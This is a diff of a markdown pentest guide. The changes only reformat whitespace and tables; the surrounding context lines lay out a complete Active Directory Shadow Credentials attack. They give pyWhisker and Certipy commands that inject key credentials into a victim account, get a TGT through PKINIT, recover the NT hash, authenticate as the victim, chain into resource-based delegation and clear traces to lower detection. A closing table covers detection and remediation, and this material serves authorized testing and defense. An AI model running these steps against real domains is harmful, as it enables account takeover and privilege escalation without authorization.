@@ -47,6 +47,7 @@ The technique was published by Elad Shamir (*"Shadow Credentials: Abusing Key Tr
 - A DC running Windows Server 2016+ with PKINIT enabled (domain functional level supporting Key Trust)
 - Network reachability to LDAP (389/636) and Kerberos (88) on a DC
 - Linux attack host with Python 3.8+; install the tooling:
+
   ```bash
   # pyWhisker (from source)
   git clone https://github.com/ShutdownRepo/pywhisker
@@ -75,6 +76,7 @@ The technique was published by Elad Shamir (*"Shadow Credentials: Abusing Key Tr
 ## Workflow
 
 ### Step 1: Confirm the write primitive
+
 List existing Key Credentials on the target to verify you have the required access. An empty or readable result confirms write access for the `add` step.
 
 ```bash
@@ -83,6 +85,7 @@ python3 pywhisker.py -d "corp.local" -u "attacker" -p "Passw0rd!" \
 ```
 
 ### Step 2: Add a Shadow Credential with pyWhisker
+
 Generate a certificate/key pair and write it into the target's `msDS-KeyCredentialLink`. pyWhisker outputs a PFX you control.
 
 ```bash
@@ -90,13 +93,16 @@ python3 pywhisker.py -d "corp.local" -u "attacker" -p "Passw0rd!" \
     --target "victim" --action "add" --filename victim_shadow
 # Produces victim_shadow.pfx and prints the PFX password
 ```
+
 Use Kerberos auth instead of a password if you only hold a ticket:
+
 ```bash
 python3 pywhisker.py -d "corp.local" -u "attacker" -k --no-pass \
     --target "victim" --action "add" --filename victim_shadow --use-ldaps
 ```
 
 ### Step 3: Request a TGT via PKINIT
+
 Use the generated PFX with PKINITtools to obtain a Kerberos TGT for the target.
 
 ```bash
@@ -106,6 +112,7 @@ python3 PKINITtools/gettgtpkinit.py \
 ```
 
 ### Step 4: Recover the NT hash
+
 Extract the target's NT hash from the AS-REP using the session key from Step 3 (`getnthash.py` reads the AS-REP encryption key, displayed by `gettgtpkinit.py`).
 
 ```bash
@@ -115,6 +122,7 @@ python3 PKINITtools/getnthash.py -key <AS-REP-KEY-FROM-STEP-3> corp.local/victim
 ```
 
 ### Step 5: One-shot alternative with Certipy
+
 Certipy's `shadow auto` performs add → PKINIT → dump hash → cleanup automatically, which is ideal for computer-account takeover.
 
 ```bash
@@ -126,6 +134,7 @@ certipy shadow auto -u 'attacker@corp.local' -p 'Passw0rd!' \
 ```
 
 ### Step 6: Use the recovered credential
+
 Authenticate with the NT hash (or the TGT) to continue the engagement.
 
 ```bash
@@ -137,6 +146,7 @@ nxc smb dc.corp.local -u victim --use-kcache
 ```
 
 ### Step 7: Chain computer takeover into RBCD (optional)
+
 When the target is a computer, the recovered key/hash lets you configure Resource-Based Constrained Delegation to impersonate any user to that host.
 
 ```bash
@@ -146,6 +156,7 @@ impacket-rbcd -delegate-from 'attacker$' -delegate-to 'WS01$' \
 ```
 
 ### Step 8: Clean up
+
 Remove the injected Key Credential to restore the object and reduce detection footprint.
 
 ```bash
@@ -160,17 +171,17 @@ certipy shadow clear -u 'attacker@corp.local' -p 'Passw0rd!' \
 ## Tools and Resources
 
 | Resource | Purpose | Link |
-|----------|---------|------|
-| pyWhisker | Python LDAP manipulation of msDS-KeyCredentialLink | https://github.com/ShutdownRepo/pywhisker |
-| Whisker | Original C# implementation | https://github.com/eladshamir/Whisker |
-| Certipy | `shadow auto` end-to-end takeover | https://github.com/ly4k/Certipy |
+| ---------- | --------- | ------ |
+| pyWhisker | Python LDAP manipulation of msDS-KeyCredentialLink | <https://github.com/ShutdownRepo/pywhisker> |
+| Whisker | Original C# implementation | <https://github.com/eladshamir/Whisker> |
+| Certipy | `shadow auto` end-to-end takeover | <https://github.com/ly4k/Certipy> |
 | PKINITtools | gettgtpkinit / getnthash | <https://github.com/dirkjanm/PKINITtools> |
-| The Hacker Recipes | Technique walkthrough & defenses | https://www.thehacker.recipes/ad/movement/kerberos/shadow-credentials |
+| The Hacker Recipes | Technique walkthrough & defenses | <https://www.thehacker.recipes/ad/movement/kerberos/shadow-credentials> |
 
 ## Detection and Remediation Notes
 
 | Area | Guidance |
-|------|----------|
+| ------ | ---------- |
 | Detection | Monitor Windows Security Event ID 5136 (directory object modified) for changes to `msDS-KeyCredentialLink`; alert when a non-AD-Connect/non-Intune principal writes the attribute. |
 | Auditing | Enable directory service object change auditing on user/computer OUs. |
 | Least privilege | Remove unnecessary `GenericWrite`/`GenericAll`/`AddKeyCredentialLink` ACEs (BloodHound `AddKeyCredentialLink` edge). |
